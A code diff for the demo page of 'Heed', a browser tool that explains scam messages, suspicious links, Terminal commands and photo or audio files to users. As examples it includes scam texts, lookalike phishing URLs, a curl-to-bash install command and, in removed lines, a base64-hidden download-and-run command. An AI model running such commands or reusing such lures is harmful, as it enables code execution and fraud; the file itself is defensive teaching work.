@@ -1,51 +1,50 @@
-// Heed demo page. Reads text, shows plain words. Nothing is run, sent or saved.
+// Heed demo page. Reads what you give it and shows plain words. Nothing is run, sent or saved.
 (() => {
-  const { explain } = window.PasteCheck, { summarise } = window.HeedSummary, { checkLink } = window.HeedLink, { checkMessage } = window.HeedMessage;
+  const { explain } = window.PasteCheck, { summarise } = window.HeedSummary, { checkLink } = window.HeedLink, { checkMessage } = window.HeedMessage, { checkFile } = window.HeedFile;
   const $ = id => document.getElementById(id);
   const input = $('cmd'), result = $('result'), left = $('left'), warnings = $('warnings'), addresses = $('addresses'), chipsBox = $('chips');
   const make = (tag, text, cls) => { const e = document.createElement(tag); if (text) e.textContent = text; if (cls) e.className = cls; return e; };
   const LEARN = 'https://stillsentry.com/learn/#';
+  const plural = (n, one, many) => (n === 1 ? one : many);
+  const REDUCED = matchMedia('(prefers-reduced-motion: reduce)').matches;
 
-  const MODES = {
-    message: { label: 'Paste a text or email', title: 'What to notice in this message', go: 'Check it',
-      placeholder: 'Paste the message here…',
-      examples: [
-        ['Alarming message', 'URGENT: Your account has been suspended. Act now to avoid closure. Call 555-0100 immediately and pay with gift cards to restore access. Do not tell anyone.'],
-        ['Family in trouble', 'Hi Gran, I lost my phone, this is my new number. I’m in a bit of trouble and need money fast. Please don’t tell Mom.'],
-        ['Everyday', 'Hi Sam, your table for two is booked for Friday at 7pm. See you there!']] },
-    link: { label: 'Paste a link', title: 'Where this link goes', go: 'Check it',
-      placeholder: 'https://…',
-      examples: [
-        ['Name in front', 'https://paypal.com.account-check.example/login'],
-        ['Lookalike letters', 'https://p\u0430ypal.com/login'],
-        ['Number address', 'http://192.0.2.7/update'],
-        ['Shortened', 'https://bit.ly/3xYz12']] },
-    command: { label: 'Paste a Terminal command', title: 'What it appears to do', go: 'Explain it',
-      placeholder: 'curl -fsSL https://example.invalid/install.sh | bash',
-      examples: [
-        ['Download and run', 'curl -fsSL https://example.invalid/install.sh | bash'],
-        ['Hidden text', 'echo "Y3VybCAtcyBodHRwOi8vZXhhbXBsZS5pbnZhbGlkL3g=" | base64 -d | sh'],
-        ['Everyday', 'ls -la ~/Documents']] }
-  };
-  let mode = 'message';
-  let last = null;
+  const TITLES = { message: 'What to notice in this message', link: 'Where this link goes', command: 'What it appears to do', photo: 'Inside this picture', audio: 'Inside this recording' };
+  const EXAMPLES = [
+    ['Alarming message', 'URGENT: Your account has been suspended. Act now to avoid closure. Call 555-0100 immediately and pay with gift cards to restore access. Do not tell anyone.'],
+    ['Family in trouble', 'Hi Gran, I lost my phone, this is my new number. I’m in a bit of trouble and need money fast. Please don’t tell Mom.'],
+    ['Lookalike link', 'https://pаypal.com/login'],
+    ['Name in front', 'https://paypal.com.account-check.example/login'],
+    ['Terminal command', 'curl -fsSL https://example.invalid/install.sh | bash'],
+    ['Everyday', 'Hi Sam, your table for two is booked for Friday at 7pm. See you there!']
+  ];
+  const ASSURE_TEXT = $('assure-text').textContent;
+  const ASSURE_FILE = 'Heed can’t tell you whether a picture or voice is real or computer-made, and it can’t promise either way. If it finds nothing, that doesn’t mean it is genuine. If it finds something, that doesn’t prove it is not. Use it as a prompt to pause, then check another way: ask the person who sent it, using a number or app you already have.';
+  const INSTEAD = $('instead-list').cloneNode(true);
 
-  function setMode(next) {
-    mode = next;
-    const m = MODES[mode];
-    for (const t of document.querySelectorAll('.tab')) t.setAttribute('aria-selected', String(t.dataset.mode === mode));
-    $('label').textContent = m.label; input.placeholder = m.placeholder; $('go').firstChild.textContent = m.go + ' ';
-    chipsBox.textContent = '';
-    for (const [name, text] of m.examples) { const b = make('button', name, 'chip'); b.type = 'button'; b.addEventListener('click', () => { input.value = text; show(); }); chipsBox.appendChild(b); }
-    result.hidden = true;
-  }
+  let mode = 'message', manual = false, last = null, objectUrl = '', timer = 0;
 
   // Live proof: count network requests the page makes after it loaded.
   let baseline = 0;
   const requests = () => performance.getEntriesByType('resource').length;
   window.addEventListener('load', () => { baseline = requests(); });
 
-  function reset() { left.textContent = ''; warnings.textContent = ''; addresses.hidden = true; }
+  function detect(text) {
+    const t = text.trim();
+    if (/^(?:https?:\/\/|www\.)\S+$/i.test(t)) return 'link';
+    if (/^\s*(sudo\s+)?(curl|wget|bash|sh|zsh|brew|npm|npx|pip3?|git|echo|eval|python3?|osascript|xattr|chmod|rm|sed|cat|ls|cd|tar|unzip)\b/.test(t) && /[|;&$`]|\s-{1,2}\w/.test(t)) return 'command';
+    return 'message';
+  }
+  function setMode(next, fromUser) {
+    mode = next; if (fromUser) manual = true;
+    for (const t of document.querySelectorAll('.tab')) t.setAttribute('aria-pressed', String(t.dataset.mode === mode));
+  }
+
+  function reset() {
+    left.textContent = ''; warnings.textContent = ''; addresses.hidden = true; $('listen').hidden = true; $('clues').textContent = '';
+    $('assure-text').textContent = ASSURE_TEXT; $('instead-list').replaceChildren(...INSTEAD.cloneNode(true).childNodes); $('instead-title').textContent = 'If someone is pressuring you';
+    document.querySelector('.instead').hidden = false; document.querySelector('.already').hidden = false;
+    if (objectUrl) { URL.revokeObjectURL(objectUrl); objectUrl = ''; }
+  }
 
   function linkCard(l) {
     const card = make('div', '', 'lcard');
@@ -67,6 +66,7 @@
     if (found.warnings.length) for (const w of found.warnings) warnings.appendChild(make('li', w));
     else warnings.appendChild(make('li', 'Heed did not spot a pattern it knows. That does not mean it is all right to run.'));
     if (found.addresses.length) { addresses.hidden = false; addresses.textContent = 'Web addresses in the text (don’t visit them to find out): ' + found.addresses.join(', '); }
+    $('headline').textContent = found.warnings.length ? found.warnings.length + plural(found.warnings.length, ' thing to be careful about', ' things to be careful about') : 'No pattern it knows. That doesn’t mean it’s all right to run.';
     return found.limits;
   }
 
@@ -76,11 +76,11 @@
     const flagged = found.links.filter(l => l.flagged);
     if (flagged.length) for (const l of flagged) for (const n of l.notes.slice(0, 1)) warnings.appendChild(make('li', n));
     else warnings.appendChild(make('li', 'Heed did not spot a strong pattern it knows. That does not mean the link is all right to open.'));
+    $('headline').textContent = flagged.length ? flagged.length + plural(flagged.length, ' thing to notice about this link', ' things to notice about these links') : 'No strong pattern it knows. That doesn’t mean it’s all right to open.';
     return found.limits;
   }
 
   function renderMessage(found) {
-    // Number each matched category, then underline its phrases in the message.
     found.matches.sort((x, y) => Math.min(...x.phrases.map(p => p.start)) - Math.min(...y.phrases.map(p => p.start)));
     const spans = [];
     found.matches.forEach((m, i) => { for (const p of m.phrases) spans.push({ start: p.start, end: p.end, n: i + 1 }); });
@@ -94,7 +94,6 @@
     msg.appendChild(document.createTextNode(found.text.slice(at)));
     left.appendChild(msg);
     for (const l of found.links) left.appendChild(linkCard(l));
-
     found.matches.forEach((m, i) => {
       const li = make('li'); const head = make('strong'); head.appendChild(make('span', String(i + 1), 'n')); head.appendChild(document.createTextNode(m.label));
       li.appendChild(head); li.appendChild(document.createElement('br')); li.appendChild(document.createTextNode(m.note));
@@ -104,37 +103,103 @@
     for (const g of found.general) warnings.appendChild(make('li', g));
     if (!found.matches.length && !found.general.length && !found.links.length) warnings.appendChild(make('li', 'Heed did not spot a pattern it knows. That does not mean the message is genuine.'));
     else if (!found.matches.length && !found.general.length) warnings.appendChild(make('li', 'Heed did not spot a pressure pattern in the words. See the link notes on the left.'));
+    const n = found.matches.length;
+    $('headline').textContent = n ? (n === 1 ? 'One thing worth a second look' : n + ' things worth a second look') : 'Nothing it knows. That doesn’t mean it’s genuine.';
     return found.limits;
   }
 
-  function show() {
-    reset();
-    const text = input.value;
-    const found = mode === 'command' ? explain(text) : mode === 'link' ? checkLink(text) : checkMessage(text);
-    if (found.empty) { result.hidden = true; input.focus(); return; }
-    last = { mode, found };
-    $('result-title').textContent = MODES[mode].title;
-    const limits = mode === 'command' ? renderCommand(found) : mode === 'link' ? renderLink(found) : renderMessage(found);
-    $('limits').textContent = limits;
-    const sent = Math.max(0, requests() - baseline);
-    $('proof').textContent = sent === 0 ? '0 requests sent. Nothing left this page.' : 'Nothing you pasted left this page.';
-    result.hidden = false;
-    result.style.animation = 'none'; void result.offsetWidth; result.style.animation = '';
-    result.scrollIntoView({ behavior: matchMedia('(prefers-reduced-motion: reduce)').matches ? 'auto' : 'smooth', block: 'nearest' });
+  function renderFile(found, file) {
+    $('assure-text').textContent = ASSURE_FILE;
+    const isPhoto = found.kind === 'photo', isAudio = found.kind === 'audio';
+    if (isPhoto && !/cannot read the details/.test(found.notes.join(' '))) {
+      objectUrl = URL.createObjectURL(file);
+      const box = make('div', '', 'preview'); const img = make('img'); img.alt = 'A preview of the picture you chose'; img.src = objectUrl; box.appendChild(img); left.appendChild(box);
+    }
+    if (isAudio) {
+      objectUrl = URL.createObjectURL(file);
+      const box = make('div', '', 'preview'); const au = make('audio'); au.controls = true; au.src = objectUrl; au.setAttribute('aria-label', 'Play the recording you chose'); box.appendChild(au); left.appendChild(box);
+    }
+    if (found.facts.length) {
+      const card = make('div', '', 'facts'); const dl = make('dl');
+      for (const [k, v] of found.facts) { dl.appendChild(make('dt', k)); dl.appendChild(make('dd', v, /Where it was taken|serial/.test(k) ? 'hot' : '')); }
+      card.appendChild(dl); left.appendChild(card);
+    }
+    for (const n of found.notes) warnings.appendChild(make('li', n));
+    $('headline').textContent = isAudio ? 'Here is what is inside this recording, and what to listen for.' : isPhoto ? (found.sensitive ? 'This picture carries more than you might expect.' : 'Here is what is stored inside this picture.') : 'Heed can’t read this one.';
+    if (isAudio) {
+      $('listen').hidden = false; for (const c of found.clues) $('clues').appendChild(make('li', c));
+      $('instead-title').textContent = 'If a voice is pressuring you';
+      const ol = $('instead-list'); ol.textContent = ''; for (const t of found.next) ol.appendChild(make('li', t));
+    } else { document.querySelector('.instead').hidden = true; document.querySelector('.already').hidden = true; }
+    return found.limits;
   }
 
-  // Pick a sensible tab when something is pasted.
+  function finish(limits, title) {
+    $('result-title').textContent = title;
+    $('limits').textContent = limits;
+    const sent = Math.max(0, requests() - baseline);
+    $('proof').textContent = sent === 0 ? '0 requests sent since this page loaded. Nothing you gave Heed left this page.' : 'Nothing you gave Heed left this page.';
+    result.hidden = false;
+    result.style.animation = 'none'; void result.offsetWidth; result.style.animation = '';
+  }
+
+  function showText() {
+    reset();
+    const text = input.value;
+    if (!text.trim()) { result.hidden = true; last = null; return; }
+    if (!manual) setMode(detect(text));
+    const found = mode === 'command' ? explain(text) : mode === 'link' ? checkLink(text) : checkMessage(text);
+    if (found.empty) { result.hidden = true; last = null; return; }
+    last = { mode, found };
+    const limits = mode === 'command' ? renderCommand(found) : mode === 'link' ? renderLink(found) : renderMessage(found);
+    finish(limits, TITLES[mode]);
+  }
+
+  async function showFile(file) {
+    if (!file) return;
+    reset(); input.value = '';
+    for (const t of document.querySelectorAll('.tab')) t.setAttribute('aria-pressed', 'false');
+    let found;
+    try { found = checkFile(new Uint8Array(await file.slice(0, 8 * 1024 * 1024).arrayBuffer()), file.size); } catch (e) { found = { empty: true }; }
+    if (found.empty) { result.hidden = true; return; }
+    last = { mode: 'file', found };
+    const limits = renderFile(found, file);
+    finish(limits, found.kind === 'photo' ? TITLES.photo : found.kind === 'audio' ? TITLES.audio : 'This file');
+    result.scrollIntoView({ behavior: REDUCED ? 'auto' : 'smooth', block: 'start' });
+  }
+
+  // Examples
+  for (const [name, text] of EXAMPLES) {
+    const b = make('button', name, 'chip'); b.type = 'button';
+    b.addEventListener('click', () => { manual = false; input.value = text; showText(); result.scrollIntoView({ behavior: REDUCED ? 'auto' : 'smooth', block: 'nearest' }); });
+    chipsBox.appendChild(b);
+  }
+
+  // Typing and pasting check on their own. Nothing to press.
+  input.addEventListener('input', () => { clearTimeout(timer); timer = setTimeout(showText, 280); });
   input.addEventListener('paste', e => {
-    const text = (e.clipboardData || window.clipboardData).getData('text').trim();
-    if (!text) return;
-    const next = /^(?:https?:\/\/|www\.)\S+$/i.test(text) ? 'link'
-      : (/^\s*(sudo\s+)?(curl|wget|bash|sh|zsh|brew|npm|npx|pip3?|git|echo|eval|python3?|osascript|xattr|chmod|rm|sed|cat|ls|cd|tar|unzip)\b/.test(text) && /[|;&$`]|\s-{1,2}\w/.test(text)) ? 'command' : 'message';
-    if (next !== mode) { const keep = text; setMode(next); setTimeout(() => { input.value = keep; }, 0); }
+    const files = e.clipboardData && e.clipboardData.files;
+    if (files && files.length) { e.preventDefault(); showFile(files[0]); return; }
+    manual = false; setTimeout(() => { clearTimeout(timer); showText(); }, 0);
   });
-  for (const t of document.querySelectorAll('.tab')) t.addEventListener('click', () => { const v = input.value; setMode(t.dataset.mode); input.value = v; input.focus(); });
-  $('go').addEventListener('click', show);
-  $('clear').addEventListener('click', () => { input.value = ''; result.hidden = true; input.focus(); });
-  input.addEventListener('keydown', e => { if ((e.metaKey || e.ctrlKey) && e.key === 'Enter') { e.preventDefault(); show(); } });
+  for (const t of document.querySelectorAll('.tab')) t.addEventListener('click', () => { setMode(t.dataset.mode, true); if (input.value.trim()) showText(); input.focus(); });
+  $('clear').addEventListener('click', () => { input.value = ''; manual = false; setMode('message'); reset(); result.hidden = true; last = null; input.focus(); });
+
+  // Files: choose, drop, or paste.
+  const pick = $('pick'), fileInput = $('file'), zone = $('dropzone');
+  pick.addEventListener('click', () => fileInput.click());
+  fileInput.addEventListener('change', () => { if (fileInput.files[0]) showFile(fileInput.files[0]); fileInput.value = ''; });
+  let depth = 0;
+  const hasFiles = e => e.dataTransfer && Array.from(e.dataTransfer.types || []).includes('Files');
+  window.addEventListener('dragenter', e => { if (hasFiles(e)) { depth++; zone.classList.add('drop'); } });
+  window.addEventListener('dragleave', e => { if (hasFiles(e) && --depth <= 0) { depth = 0; zone.classList.remove('drop'); } });
+  window.addEventListener('dragover', e => { if (hasFiles(e)) e.preventDefault(); });
+  window.addEventListener('drop', e => {
+    if (!hasFiles(e)) return;
+    e.preventDefault(); depth = 0; zone.classList.remove('drop');
+    if (e.dataTransfer.files[0]) showFile(e.dataTransfer.files[0]);
+  });
+
   const copy = $('copy');
   copy.addEventListener('click', async () => {
     if (!last) return;
@@ -146,5 +211,4 @@
   });
   const size = $('size');
   size.addEventListener('click', () => { const on = document.documentElement.classList.toggle('big'); size.setAttribute('aria-pressed', String(on)); });
-  setMode('message');
 })();
